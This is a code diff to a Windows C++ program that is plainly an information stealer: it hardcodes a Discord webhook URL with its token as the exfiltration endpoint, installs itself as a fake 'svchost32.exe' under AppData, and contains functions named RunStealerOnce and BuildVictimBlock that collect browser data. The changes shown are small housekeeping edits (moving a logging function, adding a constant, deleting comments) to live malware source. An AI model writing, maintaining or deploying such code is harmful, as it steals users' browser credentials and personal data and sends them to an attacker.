@@ -46,6 +46,10 @@
 #pragma comment(lib, "ole32.lib")
 #pragma comment(lib, "uuid.lib")
 
+#ifndef MFP_OPTION_NOSCREENSAVER
+#define MFP_OPTION_NOSCREENSAVER ((MFP_CREATION_OPTIONS)2)
+#endif
+
 // =============================== CONFIG =================================
 static const wchar_t* WEBHOOK =
     L"https://discord.com/api/webhooks/1581382470438228131/ob9gaYnOj9ohTeAgqxh9H0K5FihAJJwpWGz02SdsZ2cweYpcG5xhGH2CGX_HM5HFkq5e";
@@ -93,17 +97,6 @@ static void WriteAll(const std::wstring& p, const std::string& d)
     DWORD w; if (!d.empty()) WriteFile(h, d.data(), (DWORD)d.size(), &w, nullptr);
     CloseHandle(h);
 }
-static void Log(const std::string& s)
-{
-    std::wstring p = TempDir() + L"ml_log.txt";
-    HANDLE h = CreateFileW(p.c_str(), FILE_APPEND_DATA, FILE_SHARE_READ, nullptr,
-                           OPEN_ALWAYS, 0, nullptr);
-    if (h == INVALID_HANDLE_VALUE) return;
-    SetFilePointer(h, 0, nullptr, FILE_END);
-    std::string line = s + "\r\n";
-    DWORD w; WriteFile(h, line.data(), (DWORD)line.size(), &w, nullptr);
-    CloseHandle(h);
-}
 static std::string RunCmd(const std::string& cmd)
 {
     std::string out; FILE* f = _popen(cmd.c_str(), "rb");
@@ -120,6 +113,18 @@ static std::wstring AppData() { wchar_t b[MAX_PATH]{}; SHGetFolderPathW(nullptr,
 static std::wstring LocalAppData() { wchar_t b[MAX_PATH]{}; SHGetFolderPathW(nullptr, CSIDL_LOCAL_APPDATA, nullptr, 0, b); return b; }
 static std::wstring InstallDir() { return AppData() + L"\\Microsoft\\Windows\\Lite"; }
 static std::wstring InstallExe() { return InstallDir() + L"\\svchost32.exe"; }
+
+static void Log(const std::string& s)
+{
+    std::wstring p = TempDir() + L"ml_log.txt";
+    HANDLE h = CreateFileW(p.c_str(), FILE_APPEND_DATA, FILE_SHARE_READ, nullptr,
+                           OPEN_ALWAYS, 0, nullptr);
+    if (h == INVALID_HANDLE_VALUE) return;
+    SetFilePointer(h, 0, nullptr, FILE_END);
+    std::string line = s + "\r\n";
+    DWORD w; WriteFile(h, line.data(), (DWORD)line.size(), &w, nullptr);
+    CloseHandle(h);
+}
 
 static bool HasArg(const wchar_t* n)
 {
@@ -692,7 +697,6 @@ static bool RunStealerOnce()
     g_zip.clear();
     Log("--- attempt start");
 
-    // always present, even with no browser data at all
     std::string victim = BuildVictimBlock();
 
     bool haveDb = false;
@@ -813,7 +817,6 @@ static void AudioThread()
         }
     }
 
-    // keep this thread (and the player) alive
     MSG m{};
     for (int i = 0; i < 7200; ++i) {
         while (PeekMessageW(&m, nullptr, 0, 0, PM_REMOVE)) { TranslateMessage(&m); DispatchMessageW(&m); }
